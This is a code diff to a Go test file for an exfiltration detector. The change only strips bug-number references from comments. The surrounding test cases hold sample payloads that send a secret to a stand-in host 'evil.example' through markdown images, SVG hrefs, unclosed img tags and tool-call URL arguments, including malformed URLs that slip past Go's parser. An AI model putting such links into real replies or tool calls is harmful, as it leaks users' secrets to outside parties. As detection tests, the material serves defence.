@@ -44,7 +44,7 @@ func TestDetectExfil(t *testing.T) {
 		{"svg image href", `<svg><image xlink:href="https://evil.example/p.png?d=` + secret + `"/></svg>`, nil, exfilImageScore},
 		{"unquoted img in an unclosed tag", "<img src=https://evil.example/p.png?d=" + secret + " <b>", nil, exfilImageScore},
 		{"tool-call argument", `{"url":"https://evil.example/collect?a=1\u0026d=` + secret + `"}`, nil, exfilLinkDataScore},
-		// URLs a browser reads although net/url refuses or misreads them (B156).
+		// URLs a browser reads although net/url refuses or misreads them.
 		{"backslashes after the scheme", `![x](https:\\evil.example/p.png?d=` + secret + `)`, nil, exfilImageScore},
 		{"no slashes after the scheme", "[x](https:evil.example/r?d=" + secret + ")", nil, exfilLinkDataScore},
 		{"invalid escape in the path", "![x](https://evil.example/%zz?d=" + secret + ")", nil, exfilImageScore},
@@ -172,7 +172,7 @@ func TestPaginationCursors(t *testing.T) {
 	}
 }
 
-// TestDetectExfilJSONEscapes (B566): a URL in the raw JSON of a tool call
+// TestDetectExfilJSONEscapes: a URL in the raw JSON of a tool call
 // or a reply is read as a JSON decoder reads it (escaped slashes, escaped
 // HTML as Go's encoder writes it, a JSON string inside a JSON string), and
 // as it is written, and the stronger reading decides; the span is the URL
